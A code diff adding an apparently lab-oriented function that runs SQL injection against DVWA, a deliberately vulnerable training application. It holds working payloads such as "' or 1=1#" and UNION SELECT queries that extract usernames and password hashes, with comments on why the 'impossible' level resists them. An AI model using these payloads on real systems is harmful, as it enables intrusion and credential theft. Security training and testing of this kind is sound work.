@@ -244,8 +244,49 @@ def insecure_captcha(session, url):
     return False
 
 
-def sqli(session, url):
-    return False
+def sqli(session, url, level):
+    """Execute SQL injection tests against DVWA's SQL Injection module."""
+    s = session
+
+    if level == "low":
+        payload = "' or 1=1#"
+        r = s.get(
+            f"{url}/vulnerabilities/sqli/", params={"id": payload, "Submit": "Submit"}
+        )
+    elif level == "medium":
+        payload = "1 or 1=1 UNION SELECT user, password FROM users#"
+        r = s.post(
+            f"{url}/vulnerabilities/sqli/", data={"id": payload, "Submit": "Submit"}
+        )
+    elif level == "high":
+        payload = "' UNION SELECT user, password FROM users#"
+        s.post(
+            f"{url}/vulnerabilities/sqli/session-input.php",
+            data={"id": payload, "Submit": "Submit"},
+        )
+        r = s.get(f"{url}/vulnerabilities/sqli/")
+    elif level == "impossible":
+        # Not exploitable at this level.
+        #
+        # Why it's safe:
+        #   - Prepared statement: the query uses a bound :id placeholder, so
+        #     user input is never concatenated into the SQL string.
+        #   - Typed binding: the value is bound as an integer
+        #     (PDO::PARAM_INT / SQLITE3_INTEGER).
+        #   - Input validation: is_numeric() rejects non-numeric input and
+        #     intval() casts the rest to a real integer.
+        #   - Anti-CSRF token: verified on every form submission.
+        #
+        # Reference implementation:
+        # https://raw.githubusercontent.com/digininja/DVWA/refs/heads/master/vulnerabilities/sqli/source/impossible.php
+        return False
+    else:
+        raise ValueError(f"Unknown level: {level!r}")
+
+    # Verify
+    if level == "low":
+        return "First name:" in r.text
+    return bool(re.search(r"\b[a-f0-9]{32}\b", r.text))
 
 
 def sqli_blind(session, url):
